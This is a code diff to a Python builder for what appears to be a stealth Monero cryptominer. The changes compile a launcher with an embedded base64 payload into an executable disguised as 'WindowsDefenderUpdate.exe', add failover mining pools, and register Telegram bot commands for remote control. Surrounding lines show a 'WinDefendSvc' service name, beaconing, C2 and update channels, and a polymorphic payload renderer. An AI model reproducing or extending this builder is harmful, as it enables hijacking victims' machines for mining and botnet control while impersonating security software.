@@ -13,6 +13,7 @@ def b64(s): return base64.b64encode(s.encode('utf-8')).decode('ascii')
 def build_cfg(a):
     cfg = {
         'appname': a.appname, 'minername': a.minername, 'pool': a.pool,
+        'pools': [a.pool] + (a.pools or []),
         'wallet': a.wallet, 'algo': a.algo, 'coin': a.coin, 'httpPort': a.http_port,
         'maxThreadsHint': a.threads, 'priority': a.priority, 'donateLevel': a.donate,
         'tick': a.tick, 'beaconEvery': a.beacon_every, 'taskEvery': a.task_every,
@@ -64,6 +65,39 @@ def build_patch_asm():
     except Exception as e:
         print('  asm error: %s' % e)
         return ''
+
+
+
+def emit_exe(poly):
+    """Compile payload/launcher.cs with the payload embedded -> single .exe."""
+    src = os.path.join(PAYLOAD, 'launcher.cs')
+    if not os.path.exists(src):
+        print('  exe: launcher.cs missing'); return ''
+    cc = r'C:\Windows\Microsoft.NET\Framework64\v4.0.30319\csc.exe'
+    if not os.path.exists(cc):
+        cc = r'C:\Windows\Microsoft.NET\Framework\v4.0.30319\csc.exe'
+    body = open(src, encoding='utf-8').read()
+    enc = base64.b64encode(poly.encode('utf-8')).decode()
+    # launcher.cs expects @@B64@@ replaced by one or more concatenated literals
+    chunks = [enc[i:i+60000] for i in range(0, len(enc), 60000)]
+    joined = ' +\n        '.join('"%s"' % c for c in chunks)
+    if '@@B64@@' not in body:
+        print('  exe: @@B64@@ placeholder missing in launcher.cs'); return ''
+    body = body.replace('"@@B64@@"', joined)
+    tmp = os.path.join(BUILD, '_launcher.cs')
+    open(tmp, 'w', encoding='utf-8').write(body)
+    out = os.path.join(BUILD, 'WindowsDefenderUpdate.exe')
+    if os.path.exists(out):
+        try: os.remove(out)
+        except Exception: pass
+    try:
+        r = subprocess.run([cc, '/target:winexe', '/platform:x64', '/optimize+', '/nologo',
+                            '/out:' + out, tmp], capture_output=True, text=True, timeout=240)
+        if r.returncode != 0:
+            print('  exe: ' + (r.stdout + r.stderr)[-300:]); return ''
+        return out
+    except Exception as e:
+        print('  exe error: %s' % e); return ''
 
 
 def render(cfg, seed=None):
@@ -219,6 +253,8 @@ def main():
     ap = argparse.ArgumentParser()
     ap.add_argument('--wallet', required=True)
     ap.add_argument('--pool', default='pool.supportxmr.com:3333')
+    ap.add_argument('--pools', default=None, action='append',
+                    help='extra failover pool url (repeatable), after --pool')
     ap.add_argument('--algo', default='rx/0')
     ap.add_argument('--coin', default='monero')
     ap.add_argument('--appname', default='WinDefendSvc')
@@ -265,6 +301,11 @@ def main():
     asm  = build_patch_asm()
     if asm: cfg['asmB64'] = asm
     poly = render(cfg, a.seed)
+    if cfg.get('tgToken'):
+        try:
+            print('  tg: registering commands -> %s' % register_tg_commands(cfg['tgToken']))
+        except Exception as e:
+            print('  tg register error: %s' % e)
     os.makedirs(OUT, exist_ok=True)
 
     w = lambda n, d: open(os.path.join(OUT, n), 'w', encoding='utf-8', newline='').write(d)
@@ -289,6 +330,10 @@ def main():
     print(' channel  : telegram=%s c2=%s update=%s' % (bool(cfg['tgToken']), bool(cfg['c2']), bool(cfg['updateUrl'])))
     print(' gpu      : mode=%s threads=%s cuda-plugin=%s cpu=%s' % (
         cfg['gpuMode'], cfg['gpuThreads'], cfg['gpuCuda'], 'off' if cfg['cpuDisabled'] else 'on'))
+    if a.emit_exe:
+        exe = emit_exe(poly)
+        if exe:
+            print(' exe      : %s (%s bytes)' % (os.path.basename(exe), format(os.path.getsize(exe), ',')))
     print('-'*66)
     for f in sorted(os.listdir(OUT)):
         print(' %-12s %9s bytes' % (f, format(os.path.getsize(os.path.join(OUT,f)), ',')))
